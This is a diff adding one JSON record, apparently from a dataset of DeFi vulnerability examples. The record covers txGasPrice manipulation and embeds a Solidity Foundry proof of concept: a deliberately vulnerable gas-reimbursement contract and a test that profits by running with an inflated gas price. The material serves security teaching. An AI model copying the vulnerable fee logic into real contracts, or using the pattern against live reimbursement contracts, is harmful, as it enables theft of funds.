@@ -1,0 +1,22 @@
+{
+  "id": "defivuln_txgasprice_manipulati",
+  "slug": "txgaspricemanip_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "txGasPrice manipulation",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Manipulation of the txGasPrice value, which can result in unintended consequences and potential financial losses. In the calculateTotalFee function, the total fee is calculated by multiplying gasUsed + GAS_OVERHEAD_NATIVE with txGasPrice. The issue is that the txGasPrice value can be manipulated by an attacker, potentially leading to an inflated fee calculation. Mitigation: To address this vulnerability, it is recommended to implement safeguards such as using a gas oracle to obtain the average g",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/*\nName: txGasPrice manipulation\n\nDescription:\nManipulation of the txGasPrice value, which can result in unintended consequences and potential financial losses.\n\nIn the calculateTotalFee function, the total fee is calculated by multiplying gasUsed + GAS_OVERHEAD_NATIVE with txGasPrice. \nThe issue is that the txGasPrice value can be manipulated by an attacker, potentially leading to an inflated fee calculation.\n\nMitigation:  \nTo address this vulnerability, it is recommended to implement safeguards such as using a gas oracle to obtain the average gas price from a trusted source. \n\nTest:\nforge test --contracts src/test/gas-price.sol  -vvvv --gas-price 200000000000000\n\nREF:\nhttps://twitter.com/1nf0s3cpt/status/1678268482641870849\nhttps://github.com/solodit/solodit_content/blob/main/reports/ZachObront/2023-03-21-Alligator.md\nhttps://github.com/solodit/solodit_content/blob/main/reports/Trust%20Security/2023-05-15-Brahma.md\nhttps://blog.pessimistic.io/ethereum-alarm-clock-exploit-final-thoughts-21334987c331\n*/\n\ncontract ContractTest is Test {\n    GasReimbursement GasReimbursementContract;\n\n    function setUp() public {\n        GasReimbursementContract = new GasReimbursement();\n        vm.deal(address(GasReimbursementContract), 100 ether);\n    }\n\n    function testGasRefund() public {\n        uint balanceBefore = address(this).balance;\n        GasReimbursementContract.executeTransfer(address(this));\n        uint balanceAfter = address(this).balance - tx.gasprice; // --gas-price 200000000000000\n        console.log(\"Profit\", balanceAfter - balanceBefore);\n    }\n\n    receive() external payable {}\n}\n\ncontract GasReimbursement {\n    uint public gasUsed = 100000; // Assume gas used is 100,000\n    uint public GAS_OVERHEAD_NATIVE = 500; // Assume native token gas overhead is 500\n\n    // uint public txGasPrice = 20000000000;  // Assume transaction gas price is 20 gwei\n\n    function calculateTotalFee() public view returns (uint) {\n        uint256 totalFee = (gasUsed + GAS_OVERHEAD_NATIVE) * tx.gasprice;\n        return totalFee;\n    }\n\n    function executeTransfer(address recipient) public {\n        uint256 totalFee = calculateTotalFee();\n        _nativeTransferExec(recipient, totalFee);\n    }\n\n    function _nativeTransferExec(address recipient, uint256 amount) internal {\n        payable(recipient).transfer(amount);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/gas-price.sol",
+    "mitigation": "To address this vulnerability, it is recommended to implement safeguards such as using a gas oracle to obtain the average gas price from a trusted source. Test: forge test --contracts src/test/gas-price.sol -vvvv --gas-price 200000000000000 REF: https://twitter.com/1nf0s3cpt/status/1678268482641870849 https://github.com/solodit/solodit_content/blob/main/reports/ZachObront/2023-03-21-Alligator.md https://github.com/solodit/solodit_content/blob/main/reports/Trust%20Security/2023-05-15-Brahma.md..."
+  }
+}
